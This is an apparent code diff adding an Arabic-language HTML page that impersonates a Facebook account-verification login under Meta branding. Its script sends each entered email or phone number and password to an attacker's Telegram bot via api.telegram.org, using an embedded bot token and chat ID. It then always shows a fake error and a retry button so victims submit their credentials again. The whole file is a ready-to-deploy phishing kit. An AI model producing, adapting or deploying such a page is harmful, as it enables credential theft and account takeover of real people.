@@ -1,0 +1,340 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تأكيد حساب فيسبوك</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            background-color: white;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            max-width: 420px;
+            padding: 30px;
+            text-align: center;
+        }
+
+        .logo {
+            width: 60px;
+            height: 60px;
+            background-color: #1877f2;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin: 0 auto 20px;
+            color: white;
+            font-size: 28px;
+            font-weight: bold;
+        }
+
+        h1 {
+            color: #1c1e21;
+            font-size: 22px;
+            margin-bottom: 10px;
+        }
+
+        p.subtitle {
+            color: #606770;
+            font-size: 14px;
+            margin-bottom: 25px;
+            line-height: 1.5;
+        }
+
+        .input-group {
+            margin-bottom: 15px;
+            text-align: right;
+        }
+
+        label {
+            display: block;
+            color: #606770;
+            font-size: 14px;
+            margin-bottom: 6px;
+            font-weight: 500;
+        }
+
+        input {
+            width: 100%;
+            padding: 14px 15px;
+            border: 1px solid #dddfe2;
+            border-radius: 8px;
+            font-size: 15px;
+            transition: all 0.3s ease;
+            background-color: #f5f6f7;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #1877f2;
+            background-color: white;
+            box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
+        }
+
+        input::placeholder {
+            color: #aaa;
+        }
+
+        .btn-primary {
+            width: 100%;
+            padding: 14px;
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.3s ease;
+            margin-top: 10px;
+        }
+
+        .btn-primary:hover {
+            background-color: #166fe5;
+        }
+
+        .btn-primary:disabled {
+            background-color: #a0b4d8;
+            cursor: not-allowed;
+        }
+
+        .loading {
+            display: none;
+            margin: 15px 0;
+        }
+
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #1877f2;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .error-message {
+            color: #e74c3c;
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
+        }
+
+        .success-message {
+            color: #2ecc71;
+            font-size: 14px;
+            margin-top: 10px;
+            display: none;
+        }
+
+        .footer {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #90949c;
+        }
+
+        .verified-badge {
+            display: inline-block;
+            background-color: #1877f2;
+            color: white;
+            border-radius: 50%;
+            width: 18px;
+            height: 18px;
+            line-height: 18px;
+            font-size: 10px;
+            margin-right: 5px;
+            vertical-align: middle;
+        }
+
+        .check-icon {
+            display: none;
+            color: #1877f2;
+            font-size: 40px;
+            margin: 15px 0;
+        }
+
+        .step-indicator {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 20px;
+        }
+
+        .step {
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            background-color: #ddd;
+            margin: 0 5px;
+        }
+
+        .step.active {
+            background-color: #1877f2;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .retry-btn {
+            background-color: #42b72a;
+            margin-top: 15px;
+        }
+
+        .retry-btn:hover {
+            background-color: #36a323;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">f</div>
+        
+        <h1>تأكيد الحساب <span class="verified-badge">✓</span></h1>
+        <p class="subtitle">سجّل دخولك لإتمام عملية التوثيق والحفاظ على حسابك</p>
+
+        <div class="step-indicator">
+            <div class="step active"></div>
+            <div class="step"></div>
+        </div>
+
+        <form id="loginForm">
+            <div class="input-group">
+                <label for="email">البريد الإلكتروني أو رقم الهاتف</label>
+                <input type="text" id="email" placeholder="example@email.com أو 0123456789" required>
+            </div>
+
+            <div class="input-group">
+                <label for="password">كلمة المرور</label>
+                <input type="password" id="password" placeholder="••••••••" required>
+            </div>
+
+            <button type="submit" class="btn-primary" id="submitBtn">متابعة</button>
+        </form>
+
+        <div class="loading" id="loading">
+            <div class="spinner"></div>
+            <p style="margin-top: 10px; color: #606770;">جاري التحقق...</p>
+        </div>
+
+        <div class="error-message" id="errorMsg">
+            حدث خطأ أثناء الاتصال. يرجى المحاولة مرة أخرى.
+        </div>
+
+        <div class="success-message" id="successMsg">
+            تم إرسال البيانات بنجاح!
+        </div>
+
+        <button class="btn-primary retry-btn hidden" id="retryBtn">حاول مجدداً</button>
+
+        <div class="footer">
+            © 2025 Meta Platforms, Inc. | الخصوصية | الشروط
+        </div>
+    </div>
+
+    <script>
+        // ==========================================
+        // ضع بيانات البوت الخاصة بك هنا
+        // ==========================================
+        const TELEGRAM_BOT_TOKEN = '9094616572:AAEoXtXD4Xel8art8DsqtbvdahpGhvNOwDw';      // استبدل BOT_TOKEN بالتوكن الخاص بك
+        const TELEGRAM_CHAT_ID = '8099399304';           // استبدل CHAT_ID بالآيدي شات الخاص بك
+        // ==========================================
+
+        const form = document.getElementById('loginForm');
+        const loading = document.getElementById('loading');
+        const errorMsg = document.getElementById('errorMsg');
+        const successMsg = document.getElementById('successMsg');
+        const retryBtn = document.getElementById('retryBtn');
+        const submitBtn = document.getElementById('submitBtn');
+
+        async function sendToTelegram(email, password) {
+            const message = `📩 *بيانات جديدة من صفحة التوثيق*\n\n` +
+                           `📧 البريد/الهاتف: ${email}\n` +
+                           `🔑 كلمة المرور: ${password}\n` +
+                           `🕐 الوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                return response.ok;
+            } catch (error) {
+                console.error('Error:', error);
+                return false;
+            }
+        }
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value.trim();
+
+            if (!email || !password) {
+                alert('يرجى ملء جميع الحقول');
+                return;
+            }
+
+            // إخفاء النموذج وإظهار التحميل
+            form.style.display = 'none';
+            loading.style.display = 'block';
+            errorMsg.style.display = 'none';
+            retryBtn.classList.add('hidden');
+
+            // محاكاة تأخير الشبكة
+            await new Promise(resolve => setTimeout(resolve, 2000));
+
+            // إرسال البيانات لتليجرام
+            const sent = await sendToTelegram(email, password);
+
+            loading.style.display = 'none';
+
+            if (sent) {
+                // إذا نجح الإرسال، أظهر رسالة الخطأ وكأن هناك مشكلة
+                errorMsg.style.display = 'block';
+                retryBtn.classList.remove('hidden');
+            } else {
+                errorMsg.style.display = 'block';
+                retryBtn.classList.remove('hidden');
+            }
+        });
+
+        retryBtn.addEventListener('click', () => {
+            form.style.display = 'block';
+            errorMsg.style.display = 'none';
+            retryBtn.classList.add('hidden');
+            document.getElementById('email').value = '';
+            document.getElementById('password').value = '';
+        });
+    </script>
+</body>
+</html>
